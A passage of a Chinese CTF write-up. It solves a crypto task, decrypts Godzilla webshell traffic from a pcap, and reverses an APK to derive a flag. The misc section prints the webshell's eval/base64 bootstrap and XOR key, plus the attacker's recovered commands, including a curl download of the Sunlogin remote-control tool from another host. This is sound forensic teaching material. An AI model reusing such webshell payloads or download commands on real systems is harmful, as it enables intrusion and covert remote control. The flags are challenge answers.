+<h4 id="验证"><a href="#验证" class="headerlink" title="验证"></a>验证</h4><p>脚本不是只做解密，还做了一次<strong>正向加密回代</strong>：拿解出的明文补 PKCS7、AES 加密、SM4 加密、自定义 Base64 编码，最后与 APK 里那段硬编码串逐字符比对。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">MATCH: True</span><br></pre></td></tr></table></figure>
+
+<p>只有 MATCH 为 True 才说明三层参数（含 key、iv、字母表方向）全部正确，否则就算明文看着像 flag 也可能是巧合。</p>
+<h4 id="Flag-4"><a href="#Flag-4" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;c2b0b13be079ef9cc0d41b85e1&#125;</span><br></pre></td></tr></table></figure>
+
+<p>回执：<code>恭喜，提交的Flag正确，+420分</code>。crypto 页签 <code>1/1</code>。提交时间 14:16。</p>
+<h4 id="坑-4"><a href="#坑-4" class="headerlink" title="坑"></a>坑</h4><ul>
+<li>硬编码串是<strong>自定义 Base64</strong>（<code>ALPHA[63 - 6bit]</code>），不是标准 Base64。按标准解码得到的是错误的 48 字节，而且不会报错，只会一路错到 AES 里。</li>
+<li>第二层是 <strong>SM4-ECB</strong>（EVP nid &#x3D; 1133），不是 AES。参数形态完全一样，只有 nid 能区分。</li>
+<li>加密端有 PKCS7，解密后必须 unpad，否则 flag 尾部会多出 <code>0x10</code>×16。</li>
+<li><code>jadx all.jar</code> 在本机以 CLI 参数运行会退化成 GUI，用 <code>baksmali</code> 更稳。</li>
+<li>附件必须 <code>page.fetch</code> + JWT 直链，点下载按钮会触发多文件下载权限气泡，浏览器控制权会被夺走。</li>
+</ul>
+<h2 id="misc"><a href="#misc" class="headerlink" title="misc"></a>misc</h2><h3 id="OhMyGod"><a href="#OhMyGod" class="headerlink" title="OhMyGod"></a>OhMyGod</h3><h4 id="题目信息-5"><a href="#题目信息-5" class="headerlink" title="题目信息"></a>题目信息</h4><p>题面描述只有两个字：<strong>哥斯拉</strong>。附件 <code>22c924c59c144e1a99fc944391d5444a.zip</code>（61111 字节），解包得 <code>OhMyGod.pcapng</code>（151668 字节）和 <code>任务书.txt</code>。</p>
+<p>任务书原文：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">任务一：找到hacker下载的远控程序名</span><br><span class="line">任务二：分析hacker拿下的系统版本号</span><br><span class="line"></span><br><span class="line">flag&#123;part1_part2&#125;</span><br></pre></td></tr></table></figure>
+
+<h4 id="流量概览"><a href="#流量概览" class="headerlink" title="流量概览"></a>流量概览</h4><p>pcapng 一共 212 帧，HTTP 部分非常干净：只有攻击者 <code>10.211.55.2</code> → 被控主机 <code>10.211.55.4:80</code> 对 <code>/.userinfo.php</code> 的 POST，共 10 个。</p>
+<p>这是典型的 Godzilla（哥斯拉）PHP_XOR_BASE64 webshell 流量。POST body 长这样：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">rememberMe=eval(base64_decode(strrev(urldecode(&#x27;...&#x27;))));&amp;F2D54F35D994AC5C70AB1C0082DBD092=&lt;payload&gt;</span><br></pre></td></tr></table></figure>
+
+<p>两个参数各有用处：</p>
+<ul>
+<li><code>rememberMe</code> 是写死在 shell 里的引导代码，里面能看到 <code>$pass</code> 和被混淆的 <code>$key=&#39;230c4e2fea7845c8&#39;</code>；</li>
+<li><code>F2D54F35D994AC5C70AB1C0082DBD092</code> 才是真正的命令负载。</li>
+</ul>
+<h4 id="解密规则"><a href="#解密规则" class="headerlink" title="解密规则"></a>解密规则</h4><p>Godzilla 的 <code>encode($D, $K)</code> 是自反的，所以加解密用同一段逻辑：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">明文 = base64_decode(payload) XOR key[(i+1) &amp; 15]</span><br></pre></td></tr></table></figure>
+
+<p>请求方向解出明文 PHP；响应方向要先剥掉首尾各 16 字节的 MD5 前后缀，再 base64_decode、同样 XOR，必要时按 <code>1f 8b</code> 魔数判断并 gzip 解压。</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> subprocess, base64, urllib.parse, gzip</span><br><span class="line"></span><br><span class="line">TS = <span class="string">r&quot;D:\CaptureTheFlag\CTFTool\Wireshark\tshark.exe&quot;</span></span><br><span class="line">pcap = <span class="string">r&quot;...\OhMyGod.pcapng&quot;</span></span><br><span class="line">KEY = <span class="string">b&quot;230c4e2fea7845c8&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">xor</span>(<span class="params">d, k=KEY</span>):</span><br><span class="line">    out = <span class="built_in">bytearray</span>(d)</span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="built_in">len</span>(out)):</span><br><span class="line">        out[i] ^= k[(i + <span class="number">1</span>) &amp; <span class="number">15</span>]</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">bytes</span>(out)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">bodies</span>(<span class="params">flt</span>):</span><br><span class="line">    out = subprocess.run(</span><br><span class="line">        [TS, <span class="string">&quot;-r&quot;</span>, pcap, <span class="string">&quot;-Y&quot;</span>, flt, <span class="string">&quot;-T&quot;</span>, <span class="string">&quot;fields&quot;</span>,</span><br><span class="line">         <span class="string">&quot;-e&quot;</span>, <span class="string">&quot;frame.number&quot;</span>, <span class="string">&quot;-e&quot;</span>, <span class="string">&quot;http.file_data&quot;</span>],</span><br><span class="line">        capture_output=<span class="literal">True</span>)</span><br><span class="line">    res = []</span><br><span class="line">    <span class="keyword">for</span> l <span class="keyword">in</span> out.stdout.decode(<span class="string">&quot;utf-8&quot;</span>, <span class="string">&quot;replace&quot;</span>).splitlines():</span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">not</span> l.strip():</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line">        fr, _, hx = l.partition(<span class="string">&quot;\t&quot;</span>)</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            res.append((<span class="built_in">int</span>(fr), <span class="built_in">bytes</span>.fromhex(hx.strip())))</span><br><span class="line">        <span class="keyword">except</span> Exception:</span><br><span class="line">            <span class="keyword">pass</span></span><br><span class="line">    <span class="keyword">return</span> res</span><br></pre></td></tr></table></figure>
+
+<p>注意下标是 <code>(i+1) &amp; 15</code>，不是 <code>i &amp; 15</code>——差一位就全乱码。</p>
+<h4 id="命令序列还原"><a href="#命令序列还原" class="headerlink" title="命令序列还原"></a>命令序列还原</h4><p>按帧号解出 10 条请求，命令序列很清楚：</p>
+<table>
+<thead>
+<tr>
+<th>帧</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>63</td>
+<td><code>test</code></td>
+</tr>
+<tr>
+<td>69</td>
+<td><code>g_close</code></td>
+</tr>
+<tr>
+<td>133</td>
+<td><code>getBasicsInfo</code></td>
+</tr>
+<tr>
+<td>149</td>
+<td><code>id</code> → <code>uid=33(www-data)</code></td>
+</tr>
+<tr>
+<td>162</td>
+<td><code>ifconfig</code> → <code>10.211.55.4</code></td>
+</tr>
+<tr>
+<td>175</td>
+<td><code>pwd</code> → <code>/var/www/html</code></td>
+</tr>
+<tr>
+<td>196</td>
+<td><code>curl 10.211.55.3/sunlogin</code></td>
+</tr>
+</tbody></table>
+<p>第 196 帧回执是 <code>curl (7) Failed to connect to 10.211.55.3 port 80</code>——下载失败了，但<strong>要下载的文件名已经暴露</strong>：<code>sunlogin</code>，也就是向日葵远控。</p>
+<p>第 133 帧 <code>getBasicsInfo</code> 的响应是一份完整的 PHP 环境探测，关键行：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">OsInfo : Linux 1cePeak 5.18.0-kali5-arm64 #1 SMP Debian 5.18.5-1kali6 (2022-07-07) aarch64</span><br><span class="line">CurrentUser : icepeak</span><br><span class="line">DOCUMENT_ROOT : /var/www/html</span><br><span class="line">PHP_VERSION : 8.1.5</span><br><span class="line">SERVER_SOFTWARE : Apache/2.4.54 (Debian)</span><br></pre></td></tr></table></figure>
+
+<p>从 <code>OsInfo</code> 取系统版本号：<code>5.18.0-kali5-arm64</code>（主机名 <code>1cePeak</code>、内核 <code>5.18.5-1kali6</code>、架构 <code>aarch64</code> 都在这一行里，但任务只问版本号）。</p>
+<h4 id="Flag-5"><a href="#Flag-5" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;sunlogin_5.18.0-kali5-arm64&#125;</span><br></pre></td></tr></table></figure>
+
+<p>回执：<code>恭喜，提交的Flag正确，+210分</code>。提交时间 14:10。</p>
+<h4 id="坑-5"><a href="#坑-5" class="headerlink" title="坑"></a>坑</h4><ul>
+<li>Godzilla 的 <code>encode()</code> 下标是 <code>(i+1)&amp;15</code>，不是 <code>i&amp;15</code>。</li>
+<li>响应必须先剥 MD5 前后缀（首 16 + 尾 16）再做 Base64&#x2F;XOR，顺序错了全是乱码。</li>
+<li>响应体常是 gzip，XOR 后按魔数 <code>1f 8b</code> 判断是否解压。</li>
+<li>任务一的答案是 <code>curl .../sunlogin</code> 里的<strong>文件名</strong>，不是 webshell 工具名「哥斯拉」，也不是 <code>b.php</code> 这种 shell 文件名。</li>
+<li>版本号只取 <code>5.18.0-kali5-arm64</code>，不要把 <code>#1 SMP Debian 5.18.5-1kali6</code> 一起塞进去。</li>
+</ul>
+<h2 id="reverse"><a href="#reverse" class="headerlink" title="reverse"></a>reverse</h2><p>两题都不需要把程序跑起来：一题靠”点击计数器 + APK v2 签名证书”，一题靠”gzip 解压 + Base64”。</p>
+<h3 id="reverse-第1题-·-影子（shadow-apk）——-十亿次点击-v2-签名证书"><a href="#reverse-第1题-·-影子（shadow-apk）——-十亿次点击-v2-签名证书" class="headerlink" title="reverse 第1题 · 影子（shadow.apk）—— 十亿次点击 + v2 签名证书"></a>reverse 第1题 · 影子（shadow.apk）—— 十亿次点击 + v2 签名证书</h3><p><strong>Flag</strong>：<code>flag{7c52dc15281ff00e26df795f873fc4b984621e6a2de64f22c85fd2f24c63068b}</code></p>
+<h4 id="一句话公式"><a href="#一句话公式" class="headerlink" title="一句话公式"></a>一句话公式</h4><figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">n        = stringFromJNI(c(1000000000))</span><br><span class="line">cert_hex = hex(原 APK 签名证书的 DER 字节)      # 744 字节 → 1488 个 hex 字符</span><br><span class="line">flag     = &quot;flag&#123;&quot; + SHA256(str(n) + cert_hex).hexdigest() + &quot;&#125;&quot;</span><br></pre></td></tr></table></figure>
+
+<p><code>str(n)</code> 与 <code>cert_hex</code> 之间<strong>没有分隔符</strong>，直接首尾相接。</p>
+<h4 id="1-定位生成逻辑"><a href="#1-定位生成逻辑" class="headerlink" title="1 定位生成逻辑"></a>1 定位生成逻辑</h4><p>压缩包里只有 <code>shadow.apk</code>（3,163,621 B）。<code>classes.dex</code> 4,712,256 B，四个 ABI 各一份 <code>libshadow.so</code>；<code>com.google.shadow</code> 包下只有 <code>MainActivity</code> 和 <code>MainActivity$1</code> 两个类，其余全是 AndroidX&#x2F;Material 的资源和 <code>R$*</code>——业务逻辑一共就这么点。</p>
+<p><code>MainActivity$1.onClick</code>：先判 <code>access$000()</code>（v3，flag 是否已显示的标记），未出过就 <code>access$108()</code> 把计数器 v1 加一，再 <code>access$100()</code> 读回，<code>cmp-long</code> 与 <code>const-wide/32 0x3b9aca00</code>（1e9）比较；<code>if-ltz</code> 成立（还差）走提示分支，否则 <code>access$200()</code> &#x3D; <code>a()</code> 生成 flag、<code>access$300()</code> &#x3D; <code>d()</code> 显示到 <code>tv_flag</code>。</p>
+<p><code>a()</code> 的寄存器级序列（<code>regs=6</code>、<code>ins=1</code> → <code>this</code> 在 v5）：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">0000  const-string    v0, &#x27;flag&#123;&#x27;</span><br><span class="line">0004  const-wide/32   v1, 0x3b9aca00</span><br><span class="line">000a  invoke-direct   &#123;v5, v1, v2&#125;, MainActivity-&gt;c(long)</span><br><span class="line">0010  move-result-wide v1</span><br><span class="line">0012  invoke-virtual  &#123;v5, v1, v2&#125;, MainActivity-&gt;stringFromJNI(long)</span><br><span class="line">0018  move-result-wide v1</span><br><span class="line">001a  invoke-direct   &#123;v5&#125;, MainActivity-&gt;b()</span><br><span class="line">0020  move-result-object v3</span><br><span class="line">0022  new-instance    v4, StringBuilder</span><br><span class="line">002c  invoke-virtual  &#123;v4, v1, v2&#125;, StringBuilder-&gt;append(long)      # 先 append n 的十进制</span><br><span class="line">0034  invoke-virtual  &#123;v1, v3&#125;,     StringBuilder-&gt;append(String)    # 再 append b()</span><br><span class="line">003c  toString → MessageDigest.getInstance(&quot;SHA-256&quot;) → digest → bytesToHex → append(&#x27;&#125;&#x27;)</span><br></pre></td></tr></table></figure>
+
+<p><code>b()</code>：<code>getPackageManager().getPackageInfo(pkg, 0x40)</code>（<code>GET_SIGNATURES</code>）→ <code>PackageInfo.signatures[0].toByteArray()</code> → 逐字节 <code>%02x</code> 转小写十六进制。</p>
+<h4 id="2-还原-c-J-与-native"><a href="#2-还原-c-J-与-native" class="headerlink" title="2 还原 c(J) 与 native"></a>2 还原 c(J) 与 native</h4><p><code>c(J)</code> 全程 Java long 运算，两个常量 <code>0xDEADBEEF</code>、<code>0xABCDEF01</code> 必须按<strong>有符号 32 位</strong>扩展到 64 位（<code>-559038737</code>、<code>-1412567295</code>），中间那步 <code>+ 0x3ADE68B1</code> 之后要<strong>截到 32 位</strong>，最后一条 <code>and</code> 的掩码是 <code>-2</code>（只清最低位）：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">y = (x &gt;&gt; 3) ^ (1234567 * x)</span><br><span class="line">x = (y + 0x3ADE68B1) &amp; 0xFFFFFFFF</span><br><span class="line">z = (x &gt;&gt; 5) ^ (56789 * x)</span><br><span class="line">w = (z &gt;&gt; 7) ^ (0xDEADBEEF * z)</span><br><span class="line">return (w + 0xABCDEF01) &amp; 0xFFFFFFFE</span><br></pre></td></tr></table></figure>
+
+<p>代入 10 亿：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">c(1000000000) = 4168374164</span><br></pre></td></tr></table></figure>
+
+<p>native 侧在 <code>lib/x86_64/libshadow.so</code> 的 <code>Java_com_google_shadow_MainActivity_stringFromJNI</code>，<code>.rodata</code> 偏移 <code>0x580</code> 处正好 8 个 double，依次是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">1.2345   2882343476.0   1.0   0.00098765432   -1.0   305419896.0   2.345   0.00123456789</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">mixed = x * 0x1F2E3D4C + 0x6A7B8C9D</span><br><span class="line">y     = ((mixed &gt;&gt; 8) ^ mixed) &amp; 0xFFFFFFFF</span><br><span class="line">v     = exp(log(|y * 0.00123456789| + 1.0) * 1.2345)</span><br><span class="line">a     = int((v - 1.0) * 305419896.0) &amp; 0xFFFFFFFF        # 浮点→整数向零截断</span><br><span class="line">b     = ((a &lt;&lt; 13) ^ a) &amp; 0xFFFFFFFF</span><br><span class="line">c2    = ((b * 0xFEDCBA98) ^ (b &gt;&gt; 17)) &amp; 0xFFFFFFFF</span><br><span class="line">z     = (c2 &amp; 0x3FFFFFFF) ^ ((c2 &lt;&lt; 11) &amp; 0x7FFFF800)</span><br><span class="line">return  int(log(|z * 0.00098765432| + 1.0) * 2.345 * 2882343476.0)</span><br></pre></td></tr></table></figure>
+
+<p>代入 <code>x = 4168374164</code>：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">stringFromJNI(4168374164) = 97113156731</span><br></pre></td></tr></table></figure>
+
+<p>两个必须保留的细节：<code>ecx/eax</code> 写入带来的 <strong>32 位截断</strong>，以及浮点转整数是<strong>向零截断</strong>而不是四舍五入。Python 和 Java 各复算一遍，<code>n</code> 与最终哈希都能对上。</p>
+<p>看 native 用的命令：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">unzip shadow.apk <span class="string">&#x27;lib/x86_64/libshadow.so&#x27;</span></span><br><span class="line">objdump -d -Mintel lib/x86_64/libshadow.so</span><br><span class="line">objdump -s -j .rodata lib/x86_64/libshadow.so</span><br></pre></td></tr></table></figure>
+
+<h4 id="3-提取签名证书（本题最容易走错的一步）"><a href="#3-提取签名证书（本题最容易走错的一步）" class="headerlink" title="3 提取签名证书（本题最容易走错的一步）"></a>3 提取签名证书（本题最容易走错的一步）</h4><p>证书<strong>不在 <code>META-INF</code> 里</strong>。<code>unzip -l</code> 只能看到 <code>META-INF/androidx.*.version</code> 这类版本文件，很容易据此判断”签名被剥离、离线算不出来”——实际上从 v2 起，签名整段在 <strong>APK Signing Block</strong>：它紧贴在 ZIP 中央目录之前，<code>PK\x05\x06</code>（EOCD）记录的 <code>central_dir_offset</code> 往前 16 字节处是魔数 <code>APK Sig Block 42</code>。</p>
+<p>结构（全部小端，长度前缀）：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">EOCD                        rindex(&quot;PK\x05\x06&quot;)，+16 处是 central_dir_offset</span><br><span class="line">APK Sig Block 42            central_dir_offset - 16</span><br><span class="line">uint64 block_size           central_dir_offset - 24</span><br><span class="line">  逐条: uint64 len + uint32 id + value</span><br><span class="line">        id == 0x7109871A  → v2 签名</span><br><span class="line">        value:  uint32 len + signers</span><br><span class="line">          signers:  uint32 len + signer</span><br><span class="line">            signer:  uint32 len + signed_data</span><br><span class="line">              signed_data: [len digests] 之后是 [len certificates]</span><br><span class="line">                certificates: uint32 len + cert(DER) …   取第一张</span><br></pre></td></tr></table></figure>
+
+<p>原样本首张证书 DER <strong>744 字节</strong>（1488 个 hex 字符）。这里读的必须是<strong>原 APK</strong> 的签名：重打包会换证书，flag 也就跟着变——这正是本题”必须拿原样本”的原因。</p>
+<h4 id="4-复现脚本（只依赖标准库）"><a href="#4-复现脚本（只依赖标准库）" class="headerlink" title="4 复现脚本（只依赖标准库）"></a>4 复现脚本（只依赖标准库）</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> hashlib</span><br><span class="line"><span class="keyword">import</span> io</span><br><span class="line"><span class="keyword">import</span> math</span><br><span class="line"><span class="keyword">import</span> struct</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"><span class="keyword">import</span> zipfile</span><br><span class="line"><span class="keyword">from</span> pathlib <span class="keyword">import</span> Path</span><br><span class="line"></span><br><span class="line">MASK32 = <span class="number">0xFFFFFFFF</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">signed</span>(<span class="params">value, bits</span>):</span><br><span class="line">    sign = <span class="number">1</span> &lt;&lt; (bits - <span class="number">1</span>)</span><br><span class="line">    <span class="keyword">return</span> ((value + sign) % (sign &lt;&lt; <span class="number">1</span>)) - sign</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">read_lp</span>(<span class="params">data</span>):</span><br><span class="line">    <span class="string">&quot;&quot;&quot;读 APK v2 签名结构里的 uint32 长度前缀字段。&quot;&quot;&quot;</span></span><br><span class="line">    size = struct.unpack_from(<span class="string">&quot;&lt;I&quot;</span>, data)[<span class="number">0</span>]</span><br><span class="line">    <span class="keyword">return</span> data[<span class="number">4</span>:<span class="number">4</span> + size], data[<span class="number">4</span> + size:]</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">signing_certificate</span>(<span class="params">apk</span>):</span><br><span class="line">    eocd = apk.rindex(<span class="string">b&quot;PK\x05\x06&quot;</span>)</span><br><span class="line">    central_dir = struct.unpack_from(<span class="string">&quot;&lt;I&quot;</span>, apk, eocd + <span class="number">16</span>)[<span class="number">0</span>]</span><br><span class="line">    <span class="keyword">assert</span> apk[central_dir - <span class="number">16</span>:central_dir] == <span class="string">b&quot;APK Sig Block 42&quot;</span></span><br><span class="line">    block_size = struct.unpack_from(<span class="string">&quot;&lt;Q&quot;</span>, apk, central_dir - <span class="number">24</span>)[<span class="number">0</span>]</span><br><span class="line">    offset = central_dir - block_size</span><br><span class="line"></span><br><span class="line">    <span class="keyword">while</span> offset &lt; central_dir - <span class="number">24</span>:</span><br><span class="line">        size, entry_id = struct.unpack_from(<span class="string">&quot;&lt;QI&quot;</span>, apk, offset)</span><br><span class="line">        end = offset + <span class="number">8</span> + size</span><br><span class="line">        <span class="keyword">if</span> entry_id == <span class="number">0x7109871A</span>:</span><br><span class="line">            signers, _ = read_lp(apk[offset + <span class="number">12</span>:end])</span><br><span class="line">            signer, _ = read_lp(signers)</span><br><span class="line">            signed_data, _ = read_lp(signer)</span><br><span class="line">            _, remaining = read_lp(signed_data)      <span class="comment"># 跳过 digests</span></span><br><span class="line">            certificates, _ = read_lp(remaining)</span><br><span class="line">            cert, _ = read_lp(certificates)</span><br><span class="line">            <span class="keyword">return</span> cert</span><br><span class="line">        offset = end</span><br><span class="line"></span><br><span class="line">    <span class="keyword">raise</span> ValueError(<span class="string">&quot;找不到 APK v2 签名&quot;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">java_step</span>(<span class="params">x</span>):</span><br><span class="line">    x = (x &gt;&gt; <span class="number">3</span>) ^ signed(x * <span class="number">0x12D687</span>, <span class="number">64</span>)</span><br><span class="line">    x = (x + <span class="number">0x3ADE68B1</span>) &amp; MASK32</span><br><span class="line">    x = (x &gt;&gt; <span class="number">5</span>) ^ signed(x * <span class="number">0xDDD5</span>, <span class="number">64</span>)</span><br><span class="line">    x = (x &gt;&gt; <span class="number">7</span>) ^ signed(x * signed(<span class="number">0xDEADBEEF</span>, <span class="number">32</span>), <span class="number">64</span>)</span><br><span class="line">    <span class="keyword">return</span> (x + signed(<span class="number">0xABCDEF01</span>, <span class="number">32</span>)) &amp; <span class="number">0xFFFFFFFE</span></span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">native_step</span>(<span class="params">x, so</span>):</span><br><span class="line">    power, output_scale, one, log_scale, minus_one, exp_scale, \</span><br><span class="line">        log_factor, input_scale = struct.unpack_from(<span class="string">&quot;&lt;8d&quot;</span>, so, <span class="number">0x580</span>)</span><br><span class="line"></span><br><span class="line">    mixed = x * <span class="number">0x1F2E3D4C</span> + <span class="number">0x6A7B8C9D</span></span><br><span class="line">    y = ((mixed &gt;&gt; <span class="number">8</span>) ^ mixed) &amp; MASK32</span><br><span class="line">    value = math.exp(math.log(<span class="built_in">abs</span>(y * input_scale) + one) * power)</span><br><span class="line">    a = <span class="built_in">int</span>((value + minus_one) * exp_scale) &amp; MASK32</span><br><span class="line"></span><br><span class="line">    b = ((a &lt;&lt; <span class="number">13</span>) ^ a) &amp; MASK32</span><br><span class="line">    c = ((b * <span class="number">0xFEDCBA98</span>) ^ (b &gt;&gt; <span class="number">17</span>)) &amp; MASK32</span><br><span class="line">    z = (c &amp; <span class="number">0x3FFFFFFF</span>) ^ ((c &lt;&lt; <span class="number">11</span>) &amp; <span class="number">0x7FFFF800</span>)</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">int</span>(math.log(<span class="built_in">abs</span>(z * log_scale) + one) * log_factor * output_scale)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line">path = Path(sys.argv[<span class="number">1</span>])</span><br><span class="line"><span class="keyword">if</span> path.suffix.lower() == <span class="string">&quot;.apk&quot;</span>:</span><br><span class="line">    apk = path.read_bytes()</span><br><span class="line"><span class="keyword">else</span>:</span><br><span class="line">    <span class="keyword">with</span> zipfile.ZipFile(path) <span class="keyword">as</span> archive:</span><br><span class="line">        apk = archive.read(<span class="string">&quot;shadow.apk&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> zipfile.ZipFile(io.BytesIO(apk)) <span class="keyword">as</span> archive:</span><br><span class="line">    so = archive.read(<span class="string">&quot;lib/x86_64/libshadow.so&quot;</span>)</span><br><span class="line"></span><br><span class="line">cert = signing_certificate(apk)</span><br><span class="line">x = java_step(<span class="number">1_000_000_000</span>)</span><br><span class="line">n = native_step(x, so)</span><br><span class="line">digest = hashlib.sha256(<span class="string">f&quot;<span class="subst">&#123;n&#125;</span><span class="subst">&#123;cert.<span class="built_in">hex</span>()&#125;</span>&quot;</span>.encode(<span class="string">&quot;ascii&quot;</span>)).hexdigest()</span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;c(J) = <span class="subst">&#123;x&#125;</span>&quot;</span>)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;JNI  = <span class="subst">&#123;n&#125;</span>&quot;</span>)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;flag&#123;&#123;<span class="subst">&#123;digest&#125;</span>&#125;&#125;&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<h4 id="5-输出"><a href="#5-输出" class="headerlink" title="5 输出"></a>5 输出</h4><figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">c(J) = 4168374164</span><br><span class="line">JNI  = 97113156731</span><br><span class="line">flag&#123;7c52dc15281ff00e26df795f873fc4b984621e6a2de64f22c85fd2f24c63068b&#125;</span><br></pre></td></tr></table></figure>
